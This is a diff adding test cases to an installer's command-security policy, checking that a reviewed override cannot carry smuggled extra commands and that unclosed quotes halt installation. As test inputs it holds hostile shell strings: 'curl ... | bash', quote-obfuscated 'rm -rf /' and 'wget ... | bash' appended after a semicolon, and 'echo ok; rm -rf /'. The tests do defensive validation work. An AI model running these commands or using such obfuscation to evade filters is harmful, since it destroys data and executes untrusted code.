@@ -105,6 +105,26 @@ var _ = Describe("Noninteractive hook policy", func() {
 		Expect(recorder.Calls("bash")).To(BeEmpty())
 	})
 
+	It("keeps an override that allows a quoted command, but not what hides beside it (#1524)", func() {
+		script := "curl 'https://example.test/install' | bash"
+		settings := config.CrossPlatformSettings{Security: config.SecurityConfigField{Level: 1, AppSpecificOverrides: map[string][]config.SecurityOverrideField{
+			"script-app": {{Pattern: `^curl 'https://example\.test/install' \| bash$`, Reason: "reviewed"}},
+		}}}
+		Expect(CheckScriptCommand(settings, "script-app", script)).To(Succeed())
+		Expect(CheckScriptCommand(settings, "script-app", script+`; r"m" -rf /`)).To(MatchError(ContainSubstring("dangerous")))
+		Expect(CheckScriptCommand(settings, "script-app", script+`; w"get" https://other.test/x | b"ash"`)).To(MatchError(ContainSubstring("dangerous")))
+	})
+
+	It("stops on an unclosed quote in a packages-form script before its hooks (#1524)", func() {
+		app := types.CrossPlatformApp{
+			Name:    "script-app",
+			Hooks:   types.Hooks{PreInstall: []types.InstallCommand{{Shell: "echo hook"}}},
+			Install: []types.InstallOption{{Provider: "script", Config: map[string]any{"packages": []string{"echo", `"unclosed`}}}},
+		}
+		Expect(InstallCrossPlatformApp(context.Background(), app, config.CrossPlatformSettings{}, nil)).To(MatchError(types.ErrCommandSyntax))
+		Expect(recorder.Calls("bash")).To(BeEmpty())
+	})
+
 	It("applies the command policy to a script option's command", func() {
 		app := types.AppConfig{BaseConfig: types.BaseConfig{Name: "script-app"}, InstallMethod: "script", InstallCommand: "echo ok; rm -rf /"}
 		err := InstallApp(context.Background(), app, config.CrossPlatformSettings{}, nil)
